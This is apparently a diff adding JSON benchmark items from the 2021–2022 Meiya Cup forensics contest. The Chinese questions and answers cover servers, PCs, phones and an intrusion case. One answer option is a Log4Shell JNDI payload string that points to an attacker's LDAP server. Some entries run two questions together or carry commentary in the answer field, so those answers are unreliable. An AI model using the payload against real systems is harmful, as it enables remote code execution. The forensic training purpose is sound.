+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "server_linux"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第60题",
+      "number": 60,
+      "points": 0,
+      "category": "server_linux",
+      "question": "阿力士 FTP 服务器曾使用过什么版本的 Linux 内核？",
+      "answer": "AD",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "server_linux"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第61题",
+      "number": 61,
+      "points": 0,
+      "category": "server_linux",
+      "question": "阿力士 FTP 服务器的磁盘分区，有以下哪一种文件系统？",
+      "answer": "BE",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "server_linux"
+      ]
+    },
+    {
+      "event": "美亚杯 2021",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2021 第62题",
+      "number": 62,
+      "points": 0,
+      "category": "server_linux",
+      "question": "阿力士FTP服务器用户输入了指令______去检查现存的Docker容器 (例如 netstat lntp，请输入 netstatlntp，不要输入空格)",
+      "answer": "dockercontainerps-a",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2021美亚杯资格赛wp.pdf",
+      "modalities": [
+        "server_linux"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第1题",
+      "number": 1,
+      "points": 0,
+      "category": "mobile",
+      "question": "[填空题] 在朗尼手机于2022年9月30日的 ‘WhatsApp’ 对话里，有一段音讯 (Voice Message) 提到王 景浩会给朗尼现金多少作为租用 ‘VPN’ 的租金? (以阿拉伯数字回答) (3分)",
+      "answer": "3000",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mobile"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第2题",
+      "number": 2,
+      "points": 0,
+      "category": "server_linux",
+      "question": "[填空题] 就AGC集团网络的流媒体服务器 (Media Server)，有多少个本地用户曾经成功登录过? (以阿 拉伯数字回答) (1分)",
+      "answer": "3",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "server_linux"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第3题",
+      "number": 3,
+      "points": 0,
+      "category": "server_linux",
+      "question": "[填空题] 就AGC集团网络的流媒体服务器，有多少个本地用户曾经成功用 ‘ssh’ (Secure Shell)登录过? (以阿拉伯数字回答) (2分)",
+      "answer": "3",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "server_linux"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第4题",
+      "number": 4,
+      "points": 0,
+      "category": "server_linux",
+      "question": "[填空题] 就上述的本地用户，成功通过 ‘ssh’ 登录过该流媒体服务器多少次? (以阿拉伯数字回答) (3分)",
+      "answer": "12（答案是11，很难认同）",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "server_linux"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第5题",
+      "number": 5,
+      "points": 0,
+      "category": "mixed",
+      "question": "[单选题] 试找找记录失败的登录尝试信息. 有以下哪一个名称曾尝试用 ‘ssh:notty’ 登录该流媒体服务 器? (2分) A. iamhacker B. hacking C. hack D. hacker E. 以上皆非",
+      "answer": "C",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第7题",
+      "number": 7,
+      "points": 0,
+      "category": "server_linux",
+      "question": "[多选题] 该流媒体服务器是有使用Docker容器 (Docker Container) 的，当中包含以下哪个Docker 镜像 (Docker Image) ? (3分) A. apache2 B. ubuntu C. centos D. nginx E. hello-world F. 以上皆非",
+      "answer": "BCDE",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "server_linux"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第8题",
+      "number": 8,
+      "points": 0,
+      "category": "mixed",
+      "question": "[单选题] 就上述的Docker镜像，哪一个镜像在系统上运行中? (2分) A. apache2 B. ubuntu C. centos D. nginx E. hello-world F. 以上皆非",
+      "answer": "D",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第9题",
+      "number": 9,
+      "points": 0,
+      "category": "server_linux",
+      "question": "[多选题]该流媒体服务器是使用 ‘WordPress’ 建站 (Create Website) 的， 就 ‘比特币’ 标题， 有以下 的电子邮箱地址曾经留有评论? (2分) A. cn.wordpress.org B. root58462@mail.qq.com C. hi456@163.com D. root@163.com E. user1@localhost.net F. 以上皆非",
+      "answer": "BC",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "server_linux"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第10题",
+      "number": 10,
+      "points": 0,
+      "category": "server_linux",
+      "question": "[单选题] 该流媒体服务器里其中一个本地用户是有使用 ‘calendar’ 日历工具的, 日历内曾经提及以下 哪个网站? (3分) A. https://weibo.com B. http://www.baidu.com C. https://www.douyin.com D. https://youku.com E. https://www.binance.com F. 以上皆非",
+      "answer": "E",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "server_linux"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第12题",
+      "number": 12,
+      "points": 0,
+      "category": "mixed",
+      "question": "[单选题] 该基本镜像存储池 (Basic Storage Pool) 里储存了一些视频档案, 请找出一段儿童色情影片, 该档案的最后修改时间是什么月份? (2分) A. Jun B. Jul C. Aug D. Sep E. Oct F. 以上皆非",
+      "answer": "D",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第13题",
+      "number": 13,
+      "points": 0,
+      "category": "mixed",
+      "question": "[填空题] 承上题，拥有该段儿童色情影片的用户名称是什么? (不要输入符号，以大写英文及阿拉伯数 字回答) (1分)",
+      "answer": "ROOT",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第14题",
+      "number": 14,
+      "points": 0,
+      "category": "server_linux",
+      "question": "[填空题] 就AGC集团网络的流媒体服务器，曾经有用户搜索过有关于儿童色情影片的资料而得到搜索 结果，该用户所输入的网址是什么? (不要输入符号，以大写英文及阿拉伯数字回答，如 https://web3.c om，需回答 HTTPSWEB3COM) (2分)",
+      "answer": "HTTPSBITLY3XYI8B5",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "server_linux"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第15题",
+      "number": 15,
+      "points": 0,
+      "category": "mixed",
+      "question": "[填空题]该基本镜像存储池 (pool) 有一个快照 (Snapshot)，快照的名称是什么? (不要输入符号，以 大写英文及阿拉伯数字回答，如 media/mediapool@abc123，需回答MEDIAMEDIAPOOLABC123) (1分)",
+      "answer": "MEDIA0MEDIASTORAGEVERSION1",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第16题",
+      "number": 16,
+      "points": 0,
+      "category": "mixed",
+      "question": "[填空题] 就上述所找到的基本镜像存储池快照 (Snapshot)，它储存了多少个档案? (以阿拉伯数字回 答) (1分)",
+      "answer": "24",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第17题",
+      "number": 17,
+      "points": 0,
+      "category": "mixed",
+      "question": "[单选题] 王景浩的USB记忆棒里有一个 ‘Data’ 文件夹 (Folder)，它存有哪一种类型的密钥文件? (1 分) A. pem B. cer C. crt D. key E. 以上皆非",
+      "answer": "A",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第18题",
+      "number": 18,
+      "points": 0,
+      "category": "mixed",
+      "question": "[多选题] 承上题，‘Data’ 文件夹里有一个被加密了的档案，它是被哪一种加密方法加密? (2分) A. Symmetric B. PGP C. Twofish D. RSA E. Triple DES",
+      "answer": "AD",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第19题",
+      "number": 19,
+      "points": 0,
+      "category": "mixed",
+      "question": "[单选题] 尝试将档案解密，该档案属于哪一个类型 (File type)? (2分) A. exe B. ods C. rtf D. sql E. 以上皆非",
+      "answer": "D",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第20题",
+      "number": 20,
+      "points": 0,
+      "category": "mixed",
+      "question": "[多选题] 承上题，找出以下哪一个名字出现在该档案里? (3分) A. Armand To B. Adam Smasher C. Beverly Kot D. Huma Chan E. 以上皆非",
+      "answer": "AC",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第21题",
+      "number": 21,
+      "points": 0,
+      "category": "server_linux",
+      "question": "[单选题] 分析IP地址61.238.217.108向AGC服务器10.0.66.184发送的第一个 ‘GET’ 指令，它请求的 统一资源定位系统 (Uniform Resource Locator - URL) 是什么? (1分) A. http://155.137.195.111:8080 B. http://www.w3.org/2003/05/soap-envelope C. http://61.238.217.108:8000 D. 以上皆非",
+      "answer": "A",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "server_linux"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第22题",
+      "number": 22,
+      "points": 0,
+      "category": "server_linux",
+      "question": "[单选题] IP地址61.238.217.108曾经向AGC服务器10.0.66.184发送 ‘POST’ 指令，它在 ‘HTML Form’ 项目的 ‘uname’ 栏所输入的字符串是什么? (1分) A. root B. ${jndi:ldap://61.238.217.108:1389/a} C. application/x-www-form-urlencoded D. password",
+      "answer": "B",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "server_linux"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第23题",
+      "number": 23,
+      "points": 0,
+      "category": "server_linux",
+      "question": "[单选题] AGC服务器10.0.66.184收到IP地址61.238.217.108的 ‘POST’ 指令后，它执行了哪些行动? (2分) A. 使用端口46858连接IP地址61.238.217.108的LDAP服务器的指定端口 B. 于IP地址61.238.217.108下载了Exploit.class C. 使用端口49264连接IP地址61.238.217.108发送同步要求 D. 以上皆是",
+      "answer": "D",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "server_linux"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第24题",
+      "number": 24,
+      "points": 0,
+      "category": "server_linux",
+      "question": "[填空题] 在上述行动后，IP地址61.238.217.108利用哪个端口 (Port) 向AGC服务器10.0.66.184发出 指令? (以阿拉伯数字回答) (1分)",
+      "answer": "9001",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "server_linux"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第25题",
+      "number": 25,
+      "points": 0,
+      "category": "server_linux",
+      "question": "[多选题] AGC服务器10.0.66.184里有一个AGC目录 (Directory)，它的子目录 (Sub Directory) 包含 以下哪一个? (2分) A. Accounting B. Picture C. Staff D. Sambashare E. Retail",
+      "answer": "ACE",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "server_linux"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第26题",
+      "number": 26,
+      "points": 0,
+      "category": "server_linux",
+      "question": "[多选题] 入侵者迸入AGC服务器10.0.66.184后，他成功执行以下哪些指令? (2分) A. 檢视了readme.txt内容 B. 删除了三个档案 C. 删除了一个目录 (Directory) D. 替档案改名 E. 建立了两个txt档案",
+      "answer": "DE",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "server_linux"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第27题",
+      "number": 27,
+      "points": 0,
+      "category": "server_linux",
+      "question": "[单选题] 入侵者曾经传送一个档案到AGC服务器10.0.66.184并将它改名 (Rename)，这个档案的原 来名称是什么？ (1分) A. cGhvdG9zT0Zyb2NreQ== B. Finanical.xls C. readme.txt D. anonymous",
+      "answer": "A",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "server_linux"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第28题",
+      "number": 28,
+      "points": 0,
+      "category": "mixed",
+      "question": "[单选题] 承上题，该档案原档的建立日期是什么? (2分) A. 2022-10-21 08:10:30 (UTC+0) B. 2022-10-21 16:19:39 (UTC+0) C. 2022-10-22 08:10:30 (UTC+0) D. 2022-10-22 14:22:06 (UTC+0) E. 2022-10-22 16:19:39 (UTC+0) 案：B 这个地方pdf文件可以用wireshark导出，也可以用foremost分离后在文档信息中查看： 感觉这题还是有点问题，因为这个创建时间应该是UTF+8的时间，但是又没有对应的UTF+0的时间，所 以就只能选看起来更对的了。 29.[单选题] 承上题，该档案的SHA-256哈希值是什么? (3分) A. a6eef1… …27364c B. 54785c… …fe86f0 C. 961f2b… …647d55 D. a00e6c… …d0eaab E. 以上皆非",
+      "answer": "B",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第30题",
+      "number": 30,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[多选题] 通过取证调查结果迸行分析 (包括但不限于以上问题及情节)，以下哪项关于王景浩的推断是 正确的? (5分) A. 曾经采用他的计算机入侵AGC集团网络 B. 传播儿童色情物品 C. 于AGC集团取得大量客户资料 D. 通过VPN取得Rooney家里的IP地址 E. 企图更改AGC集团的网页",
+      "answer": "ACDE",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第31题",
+      "number": 31,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[单选题] 分析AGC-CS计算机 (Computer) 里最初的作業系統 (Windows) ，它的实際安装时间是什 么? (以时区UTC+8回答) (3分) A. 2022-09-26 14:35:17 B. 2022-09-26 21:35:17 C. 2022-09-27 05:35:17 D. 2022-10-05 03:52:15 E. 2022-10-05 11:52:15",
+      "answer": "A",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第32题",
+      "number": 32,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[单选题] AGC-CS计算机里的 ‘Acrobat DC’ 软件的安装时间是? (以时区UTC+8回答) (如答案为 2022- 12-29 16:01:59，需回答 20221229160159) (1分) A. 2022-09-28 19:01:40 B. 2022-09-28 07:18:33 C. 2022-08-30 19:01:40 D. 2022-08-30 07:18:33",
+      "answer": "A",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第33题",
+      "number": 33,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[单选题] AGC-CS计算机里的用户 ‘Carson’ 链接了一个网络磁盘机 (Network Drive)，在下列哪一个 档案有相关资料? (2分) A. \\Users\\Carson\\NTUSER.DAT B. \\Users\\admin\\NTUSER.DAT C. \\Windows\\System32\\config\\SYSTEM D. \\Windows\\System32\\config\\SOFTWARE E. \\Windows\\System32\\config\\SECURITY",
+      "answer": "A",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第34题",
+      "number": 34,
+      "points": 0,
+      "category": "disk",
+      "question": "[单选题] 承上题，用户 ‘Carson’ 连接的网络磁盘机的IP地址是什么? (1分) A. \\192.168.182.134 B. \\192.168.182.134\\photo C. \\192.168.182.134\\share D. \\192.168.182.134\\AGC E. \\192.168.182.134\\AGC photo",
+      "answer": "C",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "disk"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第35题",
+      "number": 35,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[填空题] 分析计算机里的电邮数据，当中包含嫌疑人王景浩可能的居住地址，请回答他住址的楼层 (以阿拉伯数字回答) (1分)",
+      "answer": "45",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第36题",
+      "number": 36,
+      "points": 0,
+      "category": "mixed",
+      "question": "[填空题] 承上题，王景浩使用的信用卡号码最后四位数字是? (1分)",
+      "answer": "6717",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第37题",
+      "number": 37,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[填空题] AGC-CS计算机用户 ‘Carson’ 曾经收到一个电邮并通过里面的链结下载了一个可疑的 ‘Word’ 文件，那个档案的档案名是什么? (不要输入 ‘.’，以大写英文及阿拉伯数字回答。如 Cat10.jpg， 需回答CAT10JPG) (1分)",
+      "answer": "首先找到链接：KEFMUONDOCX",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第38题",
+      "number": 38,
+      "points": 0,
+      "category": "server_linux",
+      "question": "[单选题] 承上题，分析该 ‘Word’ 文件，它的可能用途是? (3分) A. 访问一个网站 B. 记录键盘操作 C. 把档案加密 D. 改变桌面壁纸 E. 关闭计算机",
+      "answer": "A",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "server_linux"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第39题",
+      "number": 39,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[单选题] AGC-CS计算机里有一个名为 ‘admin’ 的用户，它是在何时被建立的? (以时区UTC+8回答) (1分) A. 2022-09-28 B. 2022-09-29 C. 2022-09-30 D. 2022-10-01 E. 以上皆非",
+      "answer": "B",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第40题",
+      "number": 40,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[填空题] 黑客第一次采用用户 ‘admin’ 通过远程桌面协议 (Remote Desktop Protocol - RDP) 登录 了AGC-CS计算机的时间是? (以时区UTC+8回答) (如答案为 2022-12-29 16:01:59，需回答 20221229160159) (2分)",
+      "answer": "20220929204102",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第41题",
+      "number": 41,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[填空题] 黑客入侵AGC-CS计算机后下载了一个扫描端口 (Port Scanning) 的软件，这软件的真正名 称是? (以大写英文及阿拉伯数字回答) (3分)",
+      "answer": "NIMSCAN",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第42题",
+      "number": 42,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[填空题] 承上题，黑客采用上述软件取得一些计算机的IP地址及媒体访问控制地址 (‘Media Access Control’ Address - MAC Address) 并存到一个名为 ‘ip.txt’ 的档案。 当中 ‘192.168.182.130’ 计算机 的MAC地址是什么? (不要输入 ‘：’ 或 ‘-’ ，以大写英文及阿拉伯数字回答) (3分)",
+      "answer": "9061AEC09045",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第43题",
+      "number": 43,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[填空题] AGC-CS计算机里的一个跳转列表 (Jumplist) 显示了用户 ‘admin’ 曾经采用记事本 (Notepad) 打开了一个文字档案，这个文字档的SHA-256哈希值是什么? (以大写英文及阿拉伯数字回 答) (3分)",
+      "answer": "320A98F6519748D16B8870EF4D8A606D656C5A09CF2F660AA35EBF6495824CB1（我觉得）",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第44题",
+      "number": 44,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[单选题] 黑客除了通过 ‘RDP’ 外，还采用什么软件远端控制 (Remote Control) AGC-CS计算机? (1 分) A. VNC B. Teamviewer C. Anydesk D. Splashtop Business Access E. RemotePC",
+      "answer": "B",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第45题",
+      "number": 45,
+      "points": 0,
+      "category": "mixed",
+      "question": "[填空题] AGC_Server里LVM (Logical Volume Management 逻辑卷轴管理) 的 VG (Volume Group 卷组) ‘pve’ 共有多少PE (Physical Extent 物理块) ? (以阿拉伯数字回答) (1分)",
+      "answer": "114147",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第46题",
+      "number": 46,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[填空题] AGC_Server里LVM 的 LV(邏輯卷)“pve-data” 使用了多少百分比的空間? (不用填寫 ‘%’， 以阿拉伯数字回答) (3分) 57.[单选题] 王景浩的计算机使用什么文件系统 (File System) ? (1分) A. exFAT B. APFS C. HFS D. HFS+",
+      "answer": "D",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第58题",
+      "number": 58,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[单选题] 王景浩计算机的操作系统 (Operating System) 版本是什么? (1分) A. 10.4.11 B. 10.9.5 C. 10.10.5 D. 10.11.6",
+      "answer": "D",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第59题",
+      "number": 59,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[填空题] 王景浩的计算机当前有多少个用户 (包括访客 ‘Guest’ )? (以阿拉伯数字回答) (1分)",
+      "answer": "3",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第60题",
+      "number": 60,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[填空题] 王景浩的计算机里有一个用户被删除，被删除的用户名称是什么? (以大写英文回答) (1分)",
+      "answer": "BROTHER",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
